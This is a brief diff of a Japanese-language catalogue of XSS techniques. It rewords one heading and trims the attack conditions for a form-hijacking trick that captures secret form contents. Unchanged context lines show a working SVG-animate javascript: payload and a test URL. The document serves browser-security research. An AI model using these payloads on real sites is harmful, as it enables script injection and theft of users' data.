@@ -141,7 +141,7 @@ https://vulnerabledoma.in/char_test?body=%3Csvg%20xmlns:xlink=http://www.w3.org/
 <svg xmlns:xlink=http://www.w3.org/1999/xlink><animate xlink:href=#x attributeName="xlink:href" values="&#x3000;javascript:alert(1)" /><a id=x><rect width=100 height=100 /></a>
 ```
 
-### Flashとbaseタグの利用(Safariのみ)
+### Flashと半端なbaseタグの利用(Safariのみ)
 攻撃可能条件:
 1. 任意のタグが書けるXSSがある
 2. 直後に空白文字がこないか、それ以降に`'"`がある
@@ -380,8 +380,7 @@ alert(1)//--></svg><script>0</script>
 ### 半端なformタグの利用(情報の取得のみ)
 攻撃可能条件:
 1. 任意のタグが書けるXSSがある
-2. formタグがある
-3. 秘密情報を含む既存のフォーム内容の送信先になれる位置に新たなformタグを置ける
+2. 秘密情報を含む既存のフォーム内容の送信先になれる位置に新たなformタグを置ける
 
 参考URL:
 * https://bugs.chromium.org/p/chromium/issues/detail?id=719092
